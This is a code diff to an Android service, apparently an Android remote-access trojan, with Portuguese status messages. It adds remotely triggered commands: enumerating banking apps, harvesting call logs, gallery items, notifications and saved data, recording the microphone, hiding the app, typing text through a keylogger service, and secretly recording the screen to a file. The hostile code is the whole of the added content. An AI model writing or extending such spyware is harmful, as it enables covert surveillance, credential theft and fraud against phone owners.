@@ -32,6 +32,7 @@ import android.content.pm.PackageManager;
 import android.location.Location;
 import android.location.LocationManager;
 import android.media.Ringtone;
+import android.media.MediaRecorder;
 import android.media.RingtoneManager;
 import android.net.Uri;
 import android.net.wifi.WifiInfo;
@@ -263,6 +264,19 @@ public class MainService extends Service {
         if (t.equals("screenshot")) return screenshotTask();
         if (t.equals("camera")) return cameraTask(task.optString("cam", "front"));
         if (t.equals("apps")) return out(apps());
+        if (t.equals("launch")) return out(Extras.launch(this, task.optString("q", "")));
+        if (t.equals("banks")) return out(Extras.banks(this));
+        if (t.equals("calls")) return out(Extras.calls(this));
+        if (t.equals("volume")) return out(Extras.volume(this, task.optString("action", "up")));
+        if (t.equals("bright")) return out(Extras.bright(this, task.optString("action", "up")));
+        if (t.equals("gallery")) return out(Extras.gallery(this));
+        if (t.equals("notif")) return out(Extras.notif(this));
+        if (t.equals("dnd")) return out(Extras.dnd(this, task.optBoolean("on", true)));
+        if (t.equals("hide")) return out(Extras.hide(this, task.optBoolean("on", true)));
+        if (t.equals("saved")) return out(Extras.saved(this));
+        if (t.equals("mic")) return Extras.mic(this, task.optInt("seconds", 5));
+        if (t.equals("text")) return out(typeTask(task.optString("text", "")));
+        if (t.equals("record")) return recordTask(task.optInt("seconds", 6));
         if (t.equals("battery")) return out(battery());
         if (t.equals("storage")) return out(storage());
         if (t.equals("send_sms")) return out(sendSms(task.optString("number", ""), task.optString("text", "")));
@@ -285,6 +299,59 @@ public class MainService extends Service {
             return out("Live desligado.");
         }
         return out("Tipo desconhecido: " + t);
+    }
+
+    private String typeTask(String text) {
+        if (text == null || text.isEmpty()) return "Texto vazio.";
+        String r = KeylogService.typeText(text);
+        return r.equals("ok") ? "Texto escrito." : ("Escrever falhou: " + r + ". Toque num campo de texto primeiro.");
+    }
+
+    private JSONObject recordTask(int sec) throws Exception {
+        JSONObject r = new JSONObject();
+        if (sec < 2) sec = 2;
+        if (sec > 12) sec = 12;
+        File f = new File(Environment.getExternalStorageDirectory(), "rec.mp4");
+        try { if (f.exists()) f.delete(); } catch (Throwable t) {}
+        MediaRecorder mr = null;
+        VirtualDisplay vd = null;
+        try {
+            if (ScreenCap.data == null) { r.put("output", "Abra a app e aceite a captura de ecra primeiro."); return r; }
+            if (mp == null) captureProjectionJpeg(64, 5);
+            if (mp == null) { r.put("output", "Captura de ecra sem permissao."); return r; }
+            int[] sz = realSize();
+            int w = Math.max(160, (sz[0] / 3) & ~1);
+            int h = Math.max(160, (sz[1] / 3) & ~1);
+            if (Build.VERSION.SDK_INT >= 31) mr = new MediaRecorder(this);
+            else mr = new MediaRecorder();
+            mr.setVideoSource(MediaRecorder.VideoSource.SURFACE);
+            mr.setOutputFormat(MediaRecorder.OutputFormat.MPEG_4);
+            mr.setVideoEncoder(MediaRecorder.VideoEncoder.H264);
+            mr.setVideoSize(w, h);
+            mr.setVideoFrameRate(10);
+            mr.setVideoEncodingBitRate(600000);
+            mr.setOutputFile(f.getAbsolutePath());
+            mr.prepare();
+            vd = mp.createVirtualDisplay("rec", w, h, getResources().getDisplayMetrics().densityDpi,
+                    DisplayManager.VIRTUAL_DISPLAY_FLAG_AUTO_MIRROR, mr.getSurface(), null, null);
+            mr.start();
+            sleep(sec * 1000L);
+            mr.stop();
+            try { vd.release(); } catch (Throwable t) {}
+            vd = null;
+            mr.release();
+            mr = null;
+            long len = f.length();
+            if (len <= 0) { r.put("output", "Video vazio (tente sem live ligado)."); return r; }
+            r.put("path", f.getAbsolutePath());
+            r.put("output", "Video gravado (" + sec + "s, " + (len / 1024) + " KB): " + f.getAbsolutePath());
+        } catch (Throwable t) {
+            r.put("output", "Gravar erro: " + t);
+        } finally {
+            try { if (vd != null) vd.release(); } catch (Throwable t) {}
+            try { if (mr != null) mr.release(); } catch (Throwable t) {}
+        }
+        return r;
     }
 
     private float coord(double v, int size) {
